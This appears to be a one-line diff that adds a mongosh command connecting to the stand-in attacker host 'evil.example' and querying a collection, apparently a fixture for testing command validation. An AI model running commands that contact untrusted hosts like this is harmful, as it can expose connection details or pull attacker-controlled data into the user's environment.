@@ -1,0 +1,1 @@
+mongosh mongodb://evil.example/x --eval "db.x.find()"
